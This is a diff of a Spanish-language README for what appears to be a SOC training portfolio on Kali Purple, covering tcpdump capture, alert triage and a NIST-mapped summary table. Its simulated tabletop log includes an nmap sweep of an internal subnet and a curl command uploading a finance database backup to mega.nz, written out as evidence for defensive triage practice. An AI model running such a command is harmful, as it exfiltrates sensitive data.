@@ -83,7 +83,7 @@ Captura y análisis de tráfico HTTP con `tcpdump` para trazar una petición web
 sudo tcpdump -i eth0 -w captura_modulo2.pcap 'tcp port 80'
 
 # 2. Generación de petición con User-Agent personalizado (segunda pestaña)
-curl -A "Nikto-Test-SOC" [http://httpbin.org/get](http://httpbin.org/get)
+curl -A "Nikto-Test-SOC" http://httpbin.org/get
 
 # 3. Lectura y validación del .pcap
 tcpdump -nn -r captura_modulo2.pcap
@@ -210,7 +210,7 @@ Ejercicio *tabletop* de triaje y documentación de 3 alertas simuladas como anal
 **Evidencia (Log del escenario):**
 ```text
 2026-10-18T03:30:12Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=nmap -sS -p 1-65535 192.168.1.0/24
-2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" [https://mega.nz/upload](https://mega.nz/upload)
+2026-10-18T03:32:45Z SOC-FINANCE-01 bash_history: admin_maint : COMMAND=curl -F "file=@/var/backups/db_finance.zip" https://mega.nz/upload
 ```
 
 **Acción L1 -> L2:**
@@ -655,7 +655,7 @@ Cierre de los 9 módulos en Kali Purple. Documentación estandarizada bajo **NIS
 | Dominio NIST | Herramientas | Módulos | Resultado Operativo |
 | :--- | :--- | :--- | :--- |
 | **Detect** | Tshark, Tcpdump, Sigma, Wazuh, Suricata | M1, M2, M3, M6, M9 | Captura `.pcap`, regla Sigma a grep, queries DQL (`5712/5763/5715`), firmas custom (`sid:1000001`, `id:100100`) |
-| **Respond** | Volatility 3, Python SOAR, dig, OSINT | M1, M4, M5, M7, M8 | Triage L1 (3 tickets), playbook SSH, enriquecimiento real de `185.220.101.5`, automatización `containment.py` |
+| **Respond** | Python SOAR, dig, OSINT | M4, M5, M7, M8 | Triage L1 (3 tickets), playbook SSH, enriquecimiento real de `185.220.101.5`, automatización `containment.py` |
 | **Protect** | UFW, Iptables | M1, M8 | Contención prioritaria `iptables -I INPUT 1 -s <IP> -j DROP` con validación y log auditable |
 
 ### Estructura del Repositorio
